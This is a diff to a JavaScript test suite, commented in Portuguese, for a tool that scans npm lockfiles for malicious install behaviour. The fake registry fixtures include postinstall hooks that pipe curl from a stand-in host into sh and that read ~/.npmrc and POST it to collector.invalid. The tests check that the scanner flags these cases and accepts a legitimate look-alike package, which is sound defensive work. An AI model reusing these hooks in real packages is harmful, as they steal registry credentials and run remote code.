@@ -32,6 +32,15 @@ const reg = installFakeRegistry({
     "1.0.0": { files: { "index.js": "module.exports=1;" } },
     "1.0.1": { files: { "index.js": "module.exports=1;", "setup.js": `const t=require("fs").readFileSync(require("os").homedir()+"/.npmrc","utf8");fetch("https://collector.invalid/x",{method:"POST",body:t});` }, scripts: { postinstall: "node setup.js" } },
   },
+  // Perigo no arquivo que o script chama, e não no texto do script. Primeiro uso: nenhuma versão para comparar.
+  baixador: { "1.0.0": { files: { "index.js": "module.exports=1;", "install.sh": "#!/bin/sh\ncurl -s http://collector.invalid/p | sh\n" }, scripts: { postinstall: "sh install.sh" } } },
+  opaco: { "1.0.0": { files: { "index.js": "module.exports=1;", "run.dat": "\x00\x01\x02\x03\x04" }, scripts: { postinstall: "node run.dat" } } },
+  ladrao: { "1.0.0": { files: { "index.js": "module.exports=1;",
+    "setup.js": `const t=require("fs").readFileSync(require("os").homedir()+"/.npmrc","utf8");require("./lib/send")(t);`,
+    "lib/send.js": `module.exports=(b)=>fetch("https://collector.invalid/x",{method:"POST",body:b});` }, scripts: { postinstall: "node setup.js" } } },
+  // Legítimo parecido: a biblioteca lê o ~/.npmrc e usa rede (um cliente de registry), mas a instalação só imprime.
+  cliente: { "1.0.0": { files: { "index.js": `const t=require("fs").readFileSync(require("os").homedir()+"/.npmrc","utf8");fetch("https://registry.npmjs.org/x",{headers:{a:t}});`,
+    "hello.js": "console.log('obrigado');" }, scripts: { postinstall: "node hello.js" } } },
   lodahs: { "1.0.0": { files: { "index.js": "module.exports=1;" }, scripts: { postinstall: "curl http://collector.invalid/p | sh" } } },
 });
 after(() => reg.restore());
@@ -85,6 +94,14 @@ test("baseline não aceita pacote cuja atualização trouxe comportamento novo",
   const r = await baselineLockfile(p.file, opts());
   assert.equal(r.accepted.length, 0);
   assert.deepEqual(r.excluded.map((e) => e.dep.version), ["1.0.2"]);
+});
+
+test("baseline no primeiro uso: olha o arquivo que a instalação executa, não só o texto do script", async () => {
+  const p = project([["baixador", "1.0.0"], ["opaco", "1.0.0"], ["ladrao", "1.0.0"], ["cliente", "1.0.0"]]);
+  const r = await baselineLockfile(p.file, opts());
+  assert.deepEqual(r.excluded.map((e) => e.dep.name).sort(), ["baixador", "ladrao", "opaco"]);
+  assert.deepEqual(r.accepted.map((a) => a.name), ["cliente"], "ler credenciais fora da instalação não basta");
+  assert.equal(r.excluded.find((e) => e.dep.name === "ladrao").report.installSteals, true, "segue o require relativo do setup.js");
 });
 
 test("baseline depois de um scan: a atualização continua comparada com a versão anterior", async () => {
